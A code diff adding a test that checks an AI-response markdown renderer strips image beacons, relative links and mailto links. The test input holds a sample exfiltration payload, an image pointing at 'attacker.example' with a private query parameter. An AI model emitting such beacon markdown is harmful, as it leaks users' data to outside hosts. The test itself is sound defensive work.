@@ -34,4 +34,15 @@ describe("AI response markdown", () => {
 
     expect(html).toBe("<strong>Concentration risk</strong> increased.");
   });
+
+  it("blocks image beacons and unsafe or relative links", () => {
+    const html = renderToStaticMarkup(createElement(MarkdownContent, {
+      content: "![tracker](https://attacker.example/beacon?private=1)\n\n[phishing](/settings?wallet=private) [safe](https://example.com) [email](mailto:test@example.com)",
+    }));
+    expect(html).not.toContain("<img");
+    expect(html).not.toContain("attacker.example");
+    expect(html).not.toContain("mailto:");
+    expect(html).not.toContain('href="/settings');
+    expect(html).toContain('href="https://example.com"');
+  });
 });
